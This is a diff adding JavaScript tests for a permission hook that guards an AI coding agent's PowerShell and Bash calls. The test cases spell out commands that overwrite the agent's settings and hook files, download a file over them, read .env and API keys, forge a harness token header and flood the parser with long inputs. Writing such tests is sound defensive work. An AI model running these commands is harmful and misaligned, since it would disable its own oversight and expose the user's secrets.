@@ -379,3 +379,29 @@ describe('settings.json', () => {
     for (const tool of ['Bash', 'PowerShell', 'Monitor']) assert.match(tool, new RegExp(`^(?:${guard.matcher})$`));
   });
 });
+
+describe('PowerShell: what is not understood is never weaker than plain text', () => {
+  const run = (command, who = {}) => evaluate({ tool_name: 'PowerShell', tool_input: { command }, cwd: process.cwd(), ...who }, { projectDir: process.cwd() });
+  const rank = (d) => ['allow', 'ask', 'deny'].indexOf(d);
+  const cases = [
+    ["$xml.Save('.claude/settings.json')", 'ask'], ["$doc.SaveAs('.claude/settings.json')", 'ask'], ["[IO.Compression.ZipFile]::ExtractToDirectory('a.zip','.claude/hooks')", 'ask'],
+    ["$wc.DownloadFileTaskAsync('http://x.org','.claude/settings.json')", 'ask'], ["$fso.DeleteFolder('src')", 'ask'], ["$fso.OpenTextFile('.claude/settings.json', 2)", 'ask'],
+    ["$r.Headers['x-harness-token'] = 'a'", 'deny'], ["$r.Headers.'x-harness-token' = 'a'", 'deny'], ['gi .env | % FullName | gc', 'deny'], ['gi .env | % { $_.FullName } | gc', 'deny'],
+    ['Expand-Archive a.zip .claude/hooks', 'ask'], ['${FileSystem::.env}', 'deny'], ['${Microsoft.PowerShell.Core\\FileSystem::.env}', 'deny'], ['$env:OPENAI_API_KEY', 'ask'],
+  ];
+  for (const [command, least] of cases) it(`at least ${least}: ${command}`, () => assert.ok(rank(run(command).decision) >= rank(least), run(command).decision));
+  it('everyday calls stay silent', () => {
+    for (const c of ["$x.Load('a.xml')", "$list.Add('src')", "$xml.Save('out/a.xml')", '$env:PATH', '$t = $env:TEMP', "$h['a'] = 1", "[ipaddress]::Parse('127.0.0.1')", 'gci src | % Name', "$s.Replace('a','b')", "$sb.AppendLine('a')"]) assert.equal(run(c).decision, 'allow', c);
+  });
+  it('long and nested input is decided quickly', () => {
+    const push = '; git push origin main';
+    for (const c of [`cmd /c ${'call '.repeat(20000)}`, `cmd /c ${'start '.repeat(16667)}`, `${'$x.a('.repeat(23)}${'$y.b(1) '.repeat(12000)}${')'.repeat(23)}`, `Get-Content ${'*'.repeat(40)}!`, `Get-Content ${'*a'.repeat(200)}!`]) {
+      const t = performance.now();
+      assert.equal(run(c + push).decision, 'deny', c.slice(0, 30));
+      assert.ok(performance.now() - t < 3000, `${c.slice(0, 30)}: ${performance.now() - t} ms`);
+    }
+    const t = performance.now();
+    assert.equal(evaluate({ tool_name: 'Bash', tool_input: { command: `cat ${'*'.repeat(40)}!${push}` }, cwd: process.cwd() }, { projectDir: process.cwd() }).decision, 'deny');
+    assert.ok(performance.now() - t < 3000);
+  });
+});
